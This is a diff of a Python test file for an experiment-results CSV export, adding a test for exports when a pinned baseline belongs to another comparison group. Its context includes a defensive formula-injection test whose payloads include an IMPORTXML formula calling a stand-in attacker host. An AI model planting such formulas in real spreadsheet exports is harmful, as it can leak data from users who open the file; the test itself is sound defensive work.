@@ -13,7 +13,11 @@ from accounts.models.organization import Organization
 from accounts.models.workspace import Workspace
 from model_hub.models.dataset_versions import DatasetVersion, DatasetVersionItem
 from model_hub.models.develop_dataset import Dataset
-from model_hub.models.experiments import ExperimentRun, ExperimentRunItem
+from model_hub.models.experiments import (
+    DatasetBaseline,
+    ExperimentRun,
+    ExperimentRunItem,
+)
 from model_hub.services.experiment_run_creation import create_experiment_run
 from model_hub.services.experiment_run_writes import _RUN_KEY, _digest, _identities
 from model_hub.services.external_metrics import (
@@ -433,7 +437,7 @@ def test_csv_export_neutralizes_formula_injection_cells_and_headers(
         "\r=1+1",
         ' =IMPORTXML("http://evil.example","//a")',
     ]
-    rows_spec = [
+    rows_spec: list[tuple[dict[str, str], str, dict[str, str], str]] = [
         ({"prompt": payload}, payload, {}, f"row-{idx}")
         for idx, payload in enumerate(formula_payloads)
     ]
@@ -550,3 +554,79 @@ def test_csv_export_respects_search_filter(auth_client, organization, workspace,
     assert len(rows) == 1
     assert rows[0]["input.question"] == "What is 2+2?"
     assert rows[0]["output"] == "out-row-1"
+
+
+def test_csv_export_succeeds_when_pinned_baseline_is_in_another_comparison_group(
+    auth_client, organization, workspace, user
+):
+    dataset, version_a, examples_a = _seed_dataset(
+        organization,
+        workspace,
+        user,
+        rows_spec=[({"prompt": "group-a"}, "a", {}, "row-a-1")],
+    )
+    pinned_run = _create_uploaded_run(
+        version_a, examples_a, user, name="Pinned Group A Run"
+    )
+    ExperimentRunItem.no_workspace_objects.create(
+        run=pinned_run,
+        example_id=examples_a[0].example_id,
+        trial_number=1,
+        status="completed",
+        output="group-a-output",
+    )
+    DatasetBaseline.no_workspace_objects.create(
+        dataset=dataset,
+        run=pinned_run,
+        pinned_by=user,
+    )
+
+    version_b = DatasetVersion.no_workspace_objects.create(dataset=dataset)
+    example_b = DatasetVersionItem.no_workspace_objects.create(
+        dataset_version=version_b,
+        input={"question": "group-b"},
+        expected="b",
+        metadata={"split_names": ["test"]},
+        external_id="row-b-1",
+    )
+    uploaded_run = _create_uploaded_run(
+        version_b, [example_b], user, name="Uploaded Group B Run"
+    )
+    ExperimentRunItem.no_workspace_objects.create(
+        run=uploaded_run,
+        example_id=example_b.example_id,
+        trial_number=1,
+        status="completed",
+        output="group-b-output",
+    )
+
+    # Confirm the pinned baseline in comparison group A rejects a plain read without baseline=none.
+    incompatible = auth_client.get(
+        _results_url(dataset),
+        {"runs": str(uploaded_run.id)},
+    )
+    assert incompatible.status_code == 409
+
+    # Direct export=csv omitting baseline defaults baseline=none and succeeds with 200 CSV.
+    response = auth_client.get(
+        _results_url(dataset),
+        {"runs": str(uploaded_run.id), "export": "csv"},
+    )
+    assert response.status_code == 200
+    assert response["Content-Type"].startswith("text/csv")
+    _, rows = _parse_csv(response)
+    assert len(rows) == 1
+    assert rows[0]["example_id"] == str(example_b.example_id)
+    assert rows[0]["run_id"] == str(uploaded_run.id)
+    assert rows[0]["run_name"] == "Uploaded Group B Run"
+    assert rows[0]["input.question"] == "group-b"
+    assert rows[0]["output"] == "group-b-output"
+
+    # Explicit baseline=none also succeeds cleanly.
+    explicit = auth_client.get(
+        _results_url(dataset),
+        {"runs": str(uploaded_run.id), "baseline": "none", "export": "csv"},
+    )
+    assert explicit.status_code == 200
+    _, explicit_rows = _parse_csv(explicit)
+    assert explicit_rows == rows
